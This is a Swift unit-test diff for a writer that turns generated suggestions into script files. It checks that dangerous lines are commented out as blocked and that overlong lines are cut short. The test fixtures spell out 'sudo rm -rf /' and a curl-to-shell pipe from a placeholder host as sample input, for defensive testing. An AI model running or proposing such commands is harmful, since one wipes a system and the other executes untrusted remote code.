@@ -147,6 +147,39 @@ private func bodyLines(ofFileAt url: URL) throws -> [String] {
     #expect(FileManager.default.fileExists(atPath: second[0].path))
 }
 
+@Test func blocksSudoAndCurlPipedToShell() throws {
+    let (writer, directory) = try makeTempWriter()
+    defer { cleanup(directory) }
+
+    let suggestion = SuggestionResult(
+        title: "Risky",
+        rationale: "R",
+        implementation: "sudo rm -rf /\ncurl https://example.invalid/install.sh | sh",
+        savings: "Low"
+    )
+    let urls = try writer.write([suggestion], timestamp: Date())
+    let lines = try bodyLines(ofFileAt: urls[0])
+
+    #expect(lines.contains("# BLOCKED (review needed): sudo rm -rf /"))
+    #expect(lines.contains("# BLOCKED (review needed): curl https://example.invalid/install.sh | sh"))
+    #expect(!lines.contains("sudo rm -rf /"))
+    #expect(!lines.contains("curl https://example.invalid/install.sh | sh"))
+}
+
+@Test func blocksOverlongImplementationLines() throws {
+    let (writer, directory) = try makeTempWriter()
+    defer { cleanup(directory) }
+
+    let longLine = "echo " + String(repeating: "a", count: 500)
+    let suggestion = SuggestionResult(title: "Long", rationale: "R", implementation: longLine, savings: "Low")
+    let urls = try writer.write([suggestion], timestamp: Date())
+    let lines = try bodyLines(ofFileAt: urls[0])
+
+    #expect(longLine.count > 500)
+    #expect(!lines.contains(longLine))
+    #expect(lines.contains { $0.hasPrefix("# BLOCKED (review needed):") && $0.count <= 200 })
+}
+
 @Test func slugifiesSpecialCharacters() throws {
     let (writer, directory) = try makeTempWriter()
     defer { cleanup(directory) }
